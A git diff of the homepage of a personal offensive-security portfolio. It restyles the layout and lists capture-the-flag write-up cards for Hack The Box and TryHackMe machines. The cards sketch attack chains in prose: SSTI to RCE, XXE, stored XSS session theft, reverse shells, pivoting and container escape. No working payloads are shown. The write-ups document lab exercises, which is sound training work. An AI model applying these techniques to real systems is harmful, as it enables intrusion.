@@ -6,774 +6,428 @@
   <meta name="description" content="Maks Huseynli — Offensive Security Practitioner. Structured exploit analysis, CTF writeups, and penetration testing methodology." />
   <meta name="keywords" content="offensive security, CTF, penetration testing, exploit development, OSCP, red team" />
   <meta name="author" content="Maks Huseynli" />
+  <meta name="theme-color" content="#1b1b1b" />
   <title>Maks Huseynli — Offensive Security</title>
   <link rel="preconnect" href="https://fonts.googleapis.com" />
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
-  <link href="https://fonts.googleapis.com/css2?family=DM+Mono:wght@300;400;500&family=DM+Sans:wght@300;400;500;600&display=swap" rel="stylesheet" />
-  <style>
-    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
-
-    :root {
-      --bg:        #0b0f14;
-      --bg-2:      #0f1419;
-      --bg-3:      #141b22;
-      --border:    #1e2730;
-      --border-2:  #253040;
-      --text:      #c8d0da;
-      --text-dim:  #6b7a8d;
-      --text-faint:#3a4552;
-      --accent:    #4d9de0;
-      --accent-dim:#2d6fa8;
-      --accent-glow: rgba(77,157,224,0.08);
-      --mono: 'DM Mono', monospace;
-      --sans: 'DM Sans', sans-serif;
-    }
-
-    html { scroll-behavior: smooth; }
-
-    body {
-      background: var(--bg);
-      color: var(--text);
-      font-family: var(--sans);
-      font-size: 15px;
-      line-height: 1.7;
-      -webkit-font-smoothing: antialiased;
-    }
-
-    /* ── NAV ── */
-    nav {
-      position: fixed;
-      top: 0; left: 0; right: 0;
-      z-index: 100;
-      background: rgba(11,15,20,0.85);
-      backdrop-filter: blur(12px);
-      -webkit-backdrop-filter: blur(12px);
-      border-bottom: 1px solid var(--border);
-    }
-
-    .nav-inner {
-      max-width: 1100px;
-      margin: 0 auto;
-      padding: 0 28px;
-      height: 56px;
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-    }
-
-    .nav-brand {
-      font-family: var(--mono);
-      font-size: 13px;
-      color: var(--accent);
-      letter-spacing: 0.02em;
-      text-decoration: none;
-    }
-
-    .nav-links {
-      display: flex;
-      gap: 0;
-      list-style: none;
-    }
-
-    .nav-links a {
-      font-size: 13px;
-      color: var(--text-dim);
-      text-decoration: none;
-      padding: 6px 16px;
-      border-radius: 4px;
-      transition: color 0.2s;
-      letter-spacing: 0.01em;
-    }
-
-    .nav-links a:hover { color: var(--text); }
-    .nav-links a.active { color: var(--accent); }
-
-    .nav-toggle {
-      display: none;
-      background: none;
-      border: none;
-      cursor: pointer;
-      padding: 4px;
-    }
-
-    .nav-toggle span {
-      display: block;
-      width: 22px;
-      height: 1.5px;
-      background: var(--text-dim);
-      margin: 5px 0;
-      transition: all 0.3s;
-    }
-
-    /* ── HERO ── */
-    .hero {
-      min-height: 100vh;
-      display: flex;
-      align-items: center;
-      border-bottom: 1px solid var(--border);
-      position: relative;
-      overflow: hidden;
-    }
-
-    .hero::before {
-      content: '';
-      position: absolute;
-      top: -200px; right: -200px;
-      width: 600px; height: 600px;
-      background: radial-gradient(circle, rgba(77,157,224,0.04) 0%, transparent 70%);
-      pointer-events: none;
-    }
-
-    .hero-inner {
-      max-width: 1100px;
-      margin: 0 auto;
-      padding: 120px 28px 80px;
-      width: 100%;
-    }
-
-    .hero-label {
-      font-family: var(--mono);
-      font-size: 11px;
-      color: var(--accent);
-      letter-spacing: 0.15em;
-      text-transform: uppercase;
-      margin-bottom: 28px;
-    }
-
-    .hero h1 {
-      font-size: clamp(36px, 6vw, 68px);
-      font-weight: 300;
-      line-height: 1.1;
-      letter-spacing: -0.02em;
-      color: #dce5ef;
-      margin-bottom: 16px;
-    }
-
-    .hero h1 strong {
-      font-weight: 600;
-      color: #edf2f7;
-    }
-
-    .hero-title {
-      font-family: var(--mono);
-      font-size: 13px;
-      color: var(--text-dim);
-      margin-bottom: 32px;
-    }
-
-    .hero-tagline {
-      font-size: 17px;
-      color: var(--text-dim);
-      font-weight: 300;
-      max-width: 500px;
-      line-height: 1.65;
-      margin-bottom: 56px;
-      border-left: 1px solid var(--border-2);
-      padding-left: 20px;
-    }
-
-    .hero-cta {
-      display: inline-flex;
-      align-items: center;
-      gap: 8px;
-      font-family: var(--mono);
-      font-size: 12px;
-      color: var(--text-dim);
-      text-decoration: none;
-      letter-spacing: 0.05em;
-      transition: color 0.2s;
-    }
-
-    .hero-cta:hover { color: var(--accent); }
-
-    .hero-cta::after {
-      content: '↓';
-      display: inline-block;
-      transition: transform 0.3s;
-    }
-
-    .hero-cta:hover::after { transform: translateY(3px); }
-
-    .hero-stats {
-      display: flex;
-      gap: 48px;
-      margin-top: 80px;
-      padding-top: 40px;
-      border-top: 1px solid var(--border);
-    }
-
-    .stat-item {}
-
-    .stat-num {
-      font-family: var(--mono);
-      font-size: 24px;
-      color: var(--accent);
-      font-weight: 500;
-    }
-
-    .stat-label {
-      font-size: 11px;
-      color: var(--text-faint);
-      letter-spacing: 0.08em;
-      text-transform: uppercase;
-      margin-top: 2px;
-    }
-
-    /* ── SECTION ── */
-    .section {
-      max-width: 1100px;
-      margin: 0 auto;
-      padding: 96px 28px;
-    }
-
-    .section-header {
-      display: flex;
-      align-items: baseline;
-      gap: 16px;
-      margin-bottom: 56px;
-    }
-
-    .section-label {
-      font-family: var(--mono);
-      font-size: 10px;
-      color: var(--text-faint);
-      letter-spacing: 0.15em;
-      text-transform: uppercase;
-    }
-
-    .section-title {
-      font-size: 22px;
-      font-weight: 500;
-      color: #dce5ef;
-      letter-spacing: -0.01em;
-    }
-
-    /* ── SEARCH ── */
-    .search-wrap {
-      margin-bottom: 48px;
-    }
-
-    .search-input {
-      width: 100%;
-      max-width: 380px;
-      padding: 10px 16px;
-      background: var(--bg-3);
-      border: 1px solid var(--border);
-      border-radius: 6px;
-      color: var(--text);
-      font-family: var(--mono);
-      font-size: 12px;
-      letter-spacing: 0.02em;
-      outline: none;
-      transition: border-color 0.2s;
-    }
-
-    .search-input::placeholder { color: var(--text-faint); }
-
-    .search-input:focus {
-      border-color: var(--accent-dim);
-    }
-
-    /* ── CARDS ── */
-    .cards-grid {
-      display: grid;
-      grid-template-columns: repeat(auto-fill, minmax(320px, 1fr));
-      gap: 1px;
-      background: var(--border);
-      border: 1px solid var(--border);
-      border-radius: 8px;
-      overflow: hidden;
-    }
-
-    .card {
-      background: var(--bg-2);
-      padding: 32px;
-      position: relative;
-      transition: background 0.2s;
-      display: flex;
-      flex-direction: column;
-    }
-
-    .card:hover { background: var(--bg-3); }
-
-    .card.hidden { display: none; }
-
-    .card-badges {
-      display: flex;
-      gap: 8px;
-      margin-bottom: 20px;
-    }
-
-    .badge {
-      font-family: var(--mono);
-      font-size: 10px;
-      padding: 3px 8px;
-      border-radius: 3px;
-      letter-spacing: 0.06em;
-      text-transform: uppercase;
-    }
-
-    .badge-cat {
-      background: rgba(77,157,224,0.1);
-      color: var(--accent);
-      border: 1px solid rgba(77,157,224,0.2);
-    }
-
-    .badge-easy   { background: rgba(52,199,89,0.08);  color: #34c759; border: 1px solid rgba(52,199,89,0.2); }
-    .badge-medium { background: rgba(255,159,10,0.08); color: #ff9f0a; border: 1px solid rgba(255,159,10,0.2); }
-    .badge-hard   { background: rgba(255,69,58,0.08);  color: #ff453a; border: 1px solid rgba(255,69,58,0.2); }
-
-    .card h3 {
-      font-size: 16px;
-      font-weight: 500;
-      color: #dce5ef;
-      margin-bottom: 10px;
-      letter-spacing: -0.01em;
-    }
-
-    .card p {
-      font-size: 13px;
-      color: var(--text-dim);
-      line-height: 1.6;
-      flex: 1;
-      margin-bottom: 28px;
-    }
-
-    .card-link {
-      font-family: var(--mono);
-      font-size: 11px;
-      color: var(--accent);
-      text-decoration: none;
-      letter-spacing: 0.04em;
-      display: inline-flex;
-      align-items: center;
-      gap: 6px;
-      transition: gap 0.2s;
-    }
-
-    .card-link:hover { gap: 10px; }
-
-    .card-divider {
-      width: 24px;
-      height: 1px;
-      background: var(--border-2);
-      margin-bottom: 20px;
-    }
-
-    /* ── NO RESULTS ── */
-    .no-results {
-      display: none;
-      padding: 60px 28px;
-      text-align: center;
-      font-family: var(--mono);
-      font-size: 12px;
-      color: var(--text-faint);
-      letter-spacing: 0.05em;
-    }
-
-    /* ── FOOTER ── */
-    footer {
-      border-top: 1px solid var(--border);
-      padding: 32px 28px;
-    }
-
-    .footer-inner {
-      max-width: 1100px;
-      margin: 0 auto;
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-    }
-
-    .footer-copy {
-      font-family: var(--mono);
-      font-size: 11px;
-      color: var(--text-faint);
-    }
-
-    .footer-links {
-      display: flex;
-      gap: 24px;
-    }
-
-    .footer-links a {
-      font-family: var(--mono);
-      font-size: 11px;
-      color: var(--text-faint);
-      text-decoration: none;
-      transition: color 0.2s;
-    }
-
-    .footer-links a:hover { color: var(--text-dim); }
-
-    /* ── RESPONSIVE ── */
-    @media (max-width: 640px) {
-      .hero-stats { flex-wrap: wrap; gap: 28px; }
-      .footer-inner { flex-direction: column; gap: 16px; text-align: center; }
-      .nav-links { display: none; position: absolute; top: 56px; left: 0; right: 0;
-        flex-direction: column; background: var(--bg-2); border-bottom: 1px solid var(--border);
-        padding: 12px 0; }
-      .nav-links.open { display: flex; }
-      .nav-toggle { display: block; }
-      .cards-grid { grid-template-columns: 1fr; }
-    }
-  </style>
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600&family=Schibsted+Grotesk:wght@400;500;600;700;800&display=swap" rel="stylesheet" />
+  <link rel="stylesheet" href="assets/css/site.css" />
+  <script>document.documentElement.classList.add('js')</script>
 </head>
 <body>
 
   <!-- NAV -->
-  <nav>
-    <div class="nav-inner">
-      <a class="nav-brand" href="index.html">CyberMaks</a>
-      <ul class="nav-links" id="navLinks">
-        <li><a href="#case-studies" class="active">Case Studies</a></li>
+  <header class="nav">
+    <div class="wrap nav-inner">
+      <a class="nav-brand" href="index.html">cybermaks<span>x</span></a>
+      <ul class="nav-pill" id="navLinks">
+        <li><a href="index.html" class="active">Home</a></li>
+        <li><a href="#writeups">Write-ups</a></li>
+        <li><a href="#tools">Tools</a></li>
         <li><a href="methodology.html">Methodology</a></li>
         <li><a href="about.html">About</a></li>
-        <li><a href="#tools">Tools</a></li>
         <li><a href="contact.html">Contact</a></li>
       </ul>
-      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu">
-        <span></span><span></span><span></span>
-      </button>
+      <div class="nav-tools">
+        <button class="nav-search" id="navSearch" type="button" aria-label="Search write-ups">
+          <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><circle cx="11" cy="11" r="7"/><path d="m20 20-3.5-3.5"/></svg>
+          <span class="lbl">Search</span><kbd>/</kbd>
+        </button>
+        <button class="nav-toggle" id="navToggle" type="button" aria-label="Toggle menu">
+          <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg>
+        </button>
+      </div>
     </div>
-  </nav>
+  </header>
 
   <!-- HERO -->
   <section class="hero">
-    <div class="hero-inner">
-      <p class="hero-label">// offensive security</p>
-      <h1><strong>Maks Huseynli</strong></h1>
-      <p class="hero-title">Offensive Security Practitioner</p>
-      <p class="hero-tagline">
-        Structured offensive analysis and exploit breakdowns.<br>
-        Documenting the methodology behind the compromise.
-      </p>
-      <a class="hero-cta" href="#case-studies">View case studies</a>
+    <div class="hero-ascii" id="ascii" aria-hidden="true"></div>
+    <div class="wrap hero-inner">
+      <div>
+        <h1>Maks Huseynli.<br>Offensive security,<br><em>documented.</em></h1>
+        <p class="hero-lede">Structured exploit breakdowns of web, Linux, Active Directory and ICS/OT targets — the methodology behind every compromise, written so you can follow it step by step.</p>
+        <div class="hero-actions">
+          <a class="btn btn-primary" href="writeups/redpanda.html">Read the latest write-up →</a>
+          <a class="btn btn-ghost" href="methodology.html">How I work</a>
+        </div>
+        <div class="hero-stats">
+          <div><b>16</b><span>Write-ups</span></div>
+          <div><b>1</b><span>Tool</span></div>
+          <div><b>Web + OT</b><span>Focus</span></div>
+          <div><b>OSCP</b><span>In progress</span></div>
+        </div>
+      </div>
 
-      <div class="hero-stats">
-        <div class="stat-item">
-          <div class="stat-num">16</div>
-          <div class="stat-label">Writeups</div>
+      <div class="case" aria-label="Featured write-ups">
+        <div class="case-head"><span id="caseLabel">Case 01: SSTI → XXE</span><span>Featured</span></div>
+        <div class="case-tabs" role="tablist">
+          <button class="case-tab" role="tab" aria-selected="true" data-case="0">RedPanda (HTB)</button>
+          <button class="case-tab" role="tab" aria-selected="false" data-case="1">Robots (THM)</button>
+          <button class="case-tab" role="tab" aria-selected="false" data-case="2">Umbrella (THM)</button>
         </div>
-        <div class="stat-item">
-          <div class="stat-num">1</div>
-          <div class="stat-label">Tool</div>
-        </div>
-        <div class="stat-item">
-          <div class="stat-num">Web + OT</div>
-          <div class="stat-label">Primary Focus</div>
-        </div>
-        <div class="stat-item">
-          <div class="stat-num">OSCP</div>
-          <div class="stat-label">In Progress</div>
+        <div class="case-body" role="tabpanel">
+          <h3 id="caseTitle"></h3>
+          <p id="caseSummary"></p>
+          <pre class="case-code" id="caseCode"></pre>
+          <div class="case-facts" id="caseFacts"></div>
+          <div class="case-foot">
+            <div class="tags" id="caseTags"></div>
+            <a class="btn btn-light" id="caseLink" href="#">Open write-up →</a>
+          </div>
         </div>
       </div>
     </div>
   </section>
 
-  <!-- CASE STUDIES -->
   <main>
-    <div class="section" id="case-studies">
-      <div class="section-header">
-        <span class="section-label">01</span>
-        <h2 class="section-title">Case Studies</h2>
+    <!-- WRITE-UPS -->
+    <section class="section section-light" id="writeups">
+      <div class="wrap">
+        <div class="section-head reveal">
+          <div>
+            <h2>Write-ups &amp; case studies.</h2>
+            <p>Hack The Box and TryHackMe machines broken down end to end: recon, foothold, pivot, root — and the root cause behind each step.</p>
+          </div>
+          <span class="section-meta" id="count"></span>
+        </div>
+
+        <div class="filter-bar">
+          <div class="chips" id="chips">
+            <button class="chip" aria-pressed="true" data-filter="all">All</button>
+            <button class="chip" aria-pressed="false" data-filter="web">Web</button>
+            <button class="chip" aria-pressed="false" data-filter="linux">Linux</button>
+            <button class="chip" aria-pressed="false" data-filter="ot">ICS / OT</button>
+            <button class="chip" aria-pressed="false" data-filter="ad">Active Directory</button>
+            <button class="chip" aria-pressed="false" data-filter="docker">Docker</button>
+          </div>
+          <label class="search">
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><circle cx="11" cy="11" r="7"/><path d="m20 20-3.5-3.5"/></svg>
+            <input type="search" id="searchInput" placeholder="Filter posts or tags..." aria-label="Filter write-ups" autocomplete="off" />
+          </label>
+        </div>
+
+        <div class="grid" id="grid">
+
+          <a class="post t-web reveal" href="writeups/redpanda.html" data-tags="web linux" data-search="redpanda red panda hack the box htb web linux easy java spring boot thymeleaf ssti spel blacklist bypass rce runtime exec pspy cron log injection user-agent path traversal exif artist exiftool xxe jdom saxbuilder ssh key privilege escalation">
+            <div class="post-meta"><b>Hack The Box</b><span>Easy</span></div>
+            <h3>RedPanda</h3>
+            <p>Thymeleaf SSTI behind a <code>$ _ ~</code> blacklist — bypassed with <code>*{}</code> for SpEL <code>Runtime.exec()</code> RCE. A root cron log parser trusts everything it reads: User-Agent log injection, path traversal through an EXIF <code>Artist</code> tag to our own XML, and XXE that writes root's SSH key back into it.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Web</span><span class="tag">Linux</span><span class="tag easy">Easy</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-web reveal" href="writeups/robots.html" data-tags="web linux" data-search="robots tryhackme web xss ssrf docker pivot hard robots.txt stored xss httponly session hijack phpinfo same-origin xhr php reverse shell chisel busybox network pivot mariadb mysql double md5 crack sudo curl config file -K authorized_keys apache2 loadmodule gtfobins suid privilege escalation asimov">
+            <div class="post-meta"><b>TryHackMe</b><span>Hard</span></div>
+            <h3>Robots</h3>
+            <p>A <code>robots.txt</code> leaks a hidden path where a registration form advertises <code>md5(username+ddmm)</code> — a brute-force rabbit hole. The real hint is stored XSS: a same-origin XHR steals the admin's <code>HttpOnly</code> session out of a phpinfo body. SSRF → PHP reverse shell, a <code>chisel</code> pivot to MariaDB, then sudo <code>curl -K</code> and sudo <code>apache2</code> to root.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Web</span><span class="tag">XSS / SSRF</span><span class="tag hard">Hard</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-docker reveal" href="writeups/umbrella.html" data-tags="docker linux" data-search="umbrella tryhackme docker registry api v2 anonymous image layers manifest config blob env leak credentials mysql root md5 john rockyou eval rce node express reverse shell credential reuse ssh container escape cap_mknod mknod proc pid root debugfs block device medium">
+            <div class="post-meta"><b>TryHackMe</b><span>Medium</span></div>
+            <h3>Umbrella</h3>
+            <p>An anonymous Docker Registry hands over the app image; the DB password lives in the config blob's <code>ENV</code>. MySQL dump → unsalted MD5 → login → <code>eval()</code> RCE as root in the container. Then <code>CAP_MKNOD</code> + <code>/proc/PID/root</code> + <code>debugfs</code> reads the host's raw disk.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Docker</span><span class="tag">Container Escape</span><span class="tag medium">Medium</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-ot reveal" href="writeups/brr.html" data-tags="ot" data-search="brr tryhackme ics ot scada modbus scadabr default credentials admin plc holding registers raw socket python struct mbap header protocol easy">
+            <div class="post-meta"><b>TryHackMe</b><span>Easy</span></div>
+            <h3>Brr</h3>
+            <p>ScadaBR default creds (admin:admin) expose a Modbus PLC datasource on plc:5020. Skip the SCADA frontend entirely, hand-build an MBAP header over a raw Python socket, and read the flag straight out of the PLC's holding registers.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">ICS / OT</span><span class="tag">Modbus</span><span class="tag easy">Easy</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-web reveal" href="writeups/backtrack.html" data-tags="web linux" data-search="backtrack tryhackme web linux hard path traversal tomcat war deploy ansible playbook sudo wildcard fnmatch privesc upload filter bypass double extension png php tiocsti tty pushback sigstop pspy wilbur orville">
+            <div class="post-meta"><b>TryHackMe</b><span>Hard</span></div>
+            <h3>BackTrack</h3>
+            <p>Path traversal on a Node static server leaks Tomcat creds → WAR deploy foothold. sudo ansible-playbook wildcard bypassed via fnmatch <code>../</code>. Double-extension upload bypass for the next user, then SIGSTOP + TIOCSTI ioctl TTY pushback for root.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Web</span><span class="tag">Linux</span><span class="tag hard">Hard</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-web reveal" href="writeups/support.html" data-tags="web linux" data-search="support tryhackme web linux medium phpinfo info disclosure password spray brute force lfd local file disclosure skin parameter broken access control idor cookie md5 isituser command injection shell_exec helpdesk admin">
+            <div class="post-meta"><b>TryHackMe</b><span>Medium</span></div>
+            <h3>Support</h3>
+            <p>Password spray for a helpdesk foothold, a theme switcher hiding a local file disclosure, a forged <code>isITUser</code> cookie (md5 of "true") for broken access control, IDOR to the admin account, and a "date" command that pipes straight into <code>shell_exec</code>.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Web</span><span class="tag">Access Control</span><span class="tag medium">Medium</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-web reveal" href="writeups/domino.html" data-tags="web linux" data-search="domino tryhackme web linux medium aes js secret jwt forgery rfi rce session cookie forge privesc cron password reuse">
+            <div class="post-meta"><b>TryHackMe</b><span>Medium</span></div>
+            <h3>Domino</h3>
+            <p>AES key hardcoded in frontend JS decrypts a backup config. Hydra cracks DevOps credentials, a session cookie is forged for admin, JWT verification is commented out, and RFI via <code>eval()</code> gives RCE. Password reuse and a writable root cron finish the job.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Web</span><span class="tag">Linux</span><span class="tag medium">Medium</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-ot reveal" href="writeups/helix.html" data-tags="ot linux" data-search="helix hack the box htb ics ot opcua opc ua nifi apache cve-2023-34468 rce h2 aes-gcm decrypt ssh key linux medium reactor privesc">
+            <div class="post-meta"><b>Hack The Box</b><span>Medium</span></div>
+            <h3>Helix</h3>
+            <p>Anonymous NiFi write triggers CVE-2023-34468 H2 RCE. AES-GCM property decryption and a private key from a support bundle yield user. OPC UA reactor manipulation unlocks a NOPASSWD maintenance console for root.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">ICS / OT</span><span class="tag">Linux</span><span class="tag medium">Medium</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-web reveal" href="writeups/coldstart.html" data-tags="web linux" data-search="coldstart tryhackme web linux easy ftp ssrf hostname bypass wildcard cron injection privilege escalation">
+            <div class="post-meta"><b>TryHackMe</b><span>Easy</span></div>
+            <h3>Coldstart</h3>
+            <p>Anonymous FTP leaks source code. SSRF bypasses a hostname allowlist to read internal admin notes. Wildcard injection in a cron job escalates to root.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Web</span><span class="tag">Linux</span><span class="tag easy">Easy</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-web reveal" href="writeups/silent-monitor.html" data-tags="web linux" data-search="silent monitor tryhackme web linux medium sqli auth bypass command injection newline waf bypass keepass kdbx pykeepass">
+            <div class="post-meta"><b>TryHackMe</b><span>Medium</span></div>
+            <h3>Silent Monitor</h3>
+            <p>SQLi auth bypass in both login fields. Command injection with a newline WAF bypass for RCE. A KeePass KDBX v4 database cracked with pykeepass to recover credentials.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Web</span><span class="tag">Linux</span><span class="tag medium">Medium</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-web reveal" href="writeups/interceptor.html" data-tags="web linux" data-search="interceptor tryhackme web linux medium bak source disclosure mass assignment otp bypass command injection">
+            <div class="post-meta"><b>TryHackMe</b><span>Medium</span></div>
+            <h3>Interceptor</h3>
+            <p><code>.bak</code> source disclosure leaks admin credentials. OTP bypassed via mass assignment. A client-side-only filter leaves the feed importer open to backtick command injection.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Web</span><span class="tag">Linux</span><span class="tag medium">Medium</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-web reveal" href="writeups/recruit.html" data-tags="web linux" data-search="recruit portal tryhackme web linux medium ssrf sqli log analysis">
+            <div class="post-meta"><b>TryHackMe</b><span>Medium</span></div>
+            <h3>Recruit Portal</h3>
+            <p>An exposed mail log hints at <code>config.php</code>. SSRF via <code>file://</code> reads credentials. The authenticated dashboard has raw SQLi — dumped with sqlmap for full admin access.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Web</span><span class="tag">Linux</span><span class="tag medium">Medium</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-ad reveal" href="writeups/logging.html" data-tags="ad" data-search="logging hack the box htb active directory windows hard shadow credentials esc17 wsus dll hijack">
+            <div class="post-meta"><b>Hack The Box</b><span>Hard</span></div>
+            <h3>Logging</h3>
+            <p>Shadow Credentials against an MSA, DLL hijack via scheduled task, ESC17 ADCS abuse and WSUS MitM for SYSTEM on a Windows Server 2019 DC.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Active Directory</span><span class="tag">Windows</span><span class="tag hard">Hard</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-web reveal" href="writeups/devarea.html" data-tags="web linux" data-search="devarea hack the box htb web linux medium ssrf lfi cve jar hoverfly bash binary">
+            <div class="post-meta"><b>Hack The Box</b><span>Medium</span></div>
+            <h3>DevArea</h3>
+            <p>JAR analysis, CVE-2022-46364 SSRF → LFI for credential extraction, Hoverfly command injection RCE, and a writable bash binary replaced for root.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Web</span><span class="tag">Linux</span><span class="tag medium">Medium</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-web reveal" href="writeups/conversor.html" data-tags="web" data-search="conversor hack the box htb web medium season 9">
+            <div class="post-meta"><b>Hack The Box</b><span>Medium</span></div>
+            <h3>Conversor</h3>
+            <p>Input validation analysis on a conversion utility. Exploitation via crafted payloads to reach unintended code paths and extract the flag.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Web</span><span class="tag medium">Medium</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+          <a class="post t-web reveal" href="writeups/bookstore.html" data-tags="web" data-search="bookstore tryhackme web api rest fuzzing medium">
+            <div class="post-meta"><b>TryHackMe</b><span>Medium</span></div>
+            <h3>Bookstore</h3>
+            <p>REST API enumeration through fuzzing, authentication bypass, and a local file inclusion chain leading to remote code execution.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Web</span><span class="tag">API</span><span class="tag medium">Medium</span></div><span class="post-go">Read →</span></div>
+          </a>
+
+        </div>
+        <p class="empty" id="empty" role="status">No write-ups match that filter.</p>
+
+        <!-- RESEARCH + TOOLS -->
+        <div class="split">
+        <div>
+        <h3 class="subhead" id="research">Security research</h3>
+        <div class="grid">
+          <a class="post t-res reveal" href="writeups/cve-2025-6018-6019.html">
+            <div class="post-meta"><b>Research</b><span>Advanced</span></div>
+            <h3>Exploit chain: CVE-2025-6018 + 6019</h3>
+            <p>In-depth analysis of a chained exploit path across two CVEs. Vulnerability interaction, root cause breakdown, and weaponization logic.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Linux</span><span class="tag">LPE</span><span class="tag hard">Advanced</span></div><span class="post-go">Read →</span></div>
+          </a>
+        </div>
+
+        </div>
+        <div>
+        <h3 class="subhead" id="tools">Tools</h3>
+        <div class="grid">
+          <a class="post t-tool reveal" href="projects/pcap-triage.html">
+            <div class="post-meta"><b>Tool · Python</b><span>301 tests</span></div>
+            <h3>PCAP-Triage</h3>
+            <p>Offline analysis of <code>.pcap</code> / <code>.pcapng</code>: traffic statistics, five scan detectors, ARP spoofing and DNS tunneling — plus its own MBAP parser and four Modbus/TCP detectors for function-code sweeps, dangerous writes and unauthorized masters. Deterministic JSON output.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">ICS / OT</span><span class="tag">Forensics</span></div><span class="post-go">Project →</span></div>
+          </a>
+        </div>
+        </div>
+        </div>
       </div>
+    </section>
 
-      <div class="search-wrap">
-        <input
-          type="search"
-          class="search-input"
-          id="searchInput"
-          placeholder="Filter by keyword..."
-          aria-label="Filter case studies"
-          autocomplete="off"
-        />
+    <!-- METHODOLOGY -->
+    <section class="section section-dark" id="method">
+      <div class="wrap">
+        <div class="section-head reveal">
+          <div>
+            <h2>How I break a box.</h2>
+            <p>Six stages behind every write-up — from mapping the surface to root-causing the last misconfiguration.</p>
+          </div>
+          <span class="section-meta" id="stageMeta">Stage 01 of 06</span>
+        </div>
+
+        <div class="stages" role="tablist" id="stages">
+          <button class="stage" role="tab" style="--c:#60a5fa" data-stage="0"><small>01</small><strong>Surface Mapping</strong><span>Map every service and entry point before forming hypotheses.</span></button>
+          <button class="stage" role="tab" style="--c:#a78bfa" data-stage="1"><small>02</small><strong>Enumeration</strong><span>Versions, misconfigs, hidden paths, auth flows.</span></button>
+          <button class="stage" role="tab" style="--c:#fbbf24" data-stage="2"><small>03</small><strong>Validation</strong><span>Prove each finding in isolation, drop false paths early.</span></button>
+          <button class="stage" role="tab" style="--c:#ff5a36" data-stage="3"><small>04</small><strong>Exploit Adaptation</strong><span>Understand the exploit, then tailor it to the target.</span></button>
+          <button class="stage" role="tab" style="--c:#34d399" data-stage="4"><small>05</small><strong>Privilege Escalation</strong><span>SUID, sudo, cron, creds — every path documented first.</span></button>
+          <button class="stage" role="tab" style="--c:#f472b6" data-stage="5"><small>06</small><strong>Post-Exploitation</strong><span>Root-cause each step. The write-up starts here.</span></button>
+        </div>
+
+        <div class="stage-detail">
+          <div>
+            <div class="label" id="stageCmdLabel">Command — stage 01</div>
+            <pre class="term" id="stageCmd"></pre>
+          </div>
+          <div>
+            <div class="label">Goal</div>
+            <p id="stageGoal"></p>
+            <div class="tags" id="stageTags"></div>
+          </div>
+        </div>
       </div>
-
-      <div class="cards-grid" id="cardsGrid">
-
-        <article class="card" data-search="redpanda red panda hack the box htb web linux easy java spring boot thymeleaf ssti spel blacklist bypass rce runtime exec pspy cron log injection user-agent path traversal exif artist exiftool xxe jdom saxbuilder ssh key privilege escalation">
-          <div class="card-badges">
-            <span class="badge badge-cat">Web</span>
-            <span class="badge badge-cat">Linux</span>
-            <span class="badge badge-easy">Easy</span>
-          </div>
-          <h3>RedPanda — Hack The Box</h3>
-          <div class="card-divider"></div>
-          <p>Thymeleaf SSTI behind a <code>$ _ ~</code> blacklist — bypassed with <code>*{}</code> for SpEL <code>Runtime.exec()</code> RCE. A root cron log parser trusts everything it reads: User-Agent log injection, path traversal through an EXIF <code>Artist</code> tag to our own XML, and XXE that writes root's SSH key back into it.</p>
-          <a class="card-link" href="writeups/redpanda.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="robots tryhackme web xss ssrf docker pivot hard robots.txt stored xss httponly session hijack phpinfo same-origin xhr php reverse shell chisel busybox network pivot mariadb mysql double md5 crack sudo curl config file -K authorized_keys apache2 loadmodule gtfobins suid privilege escalation asimov">
-          <div class="card-badges">
-            <span class="badge badge-cat">Web</span>
-            <span class="badge badge-cat">XSS / SSRF</span>
-            <span class="badge badge-hard">Hard</span>
-          </div>
-          <h3>Robots — TryHackMe</h3>
-          <div class="card-divider"></div>
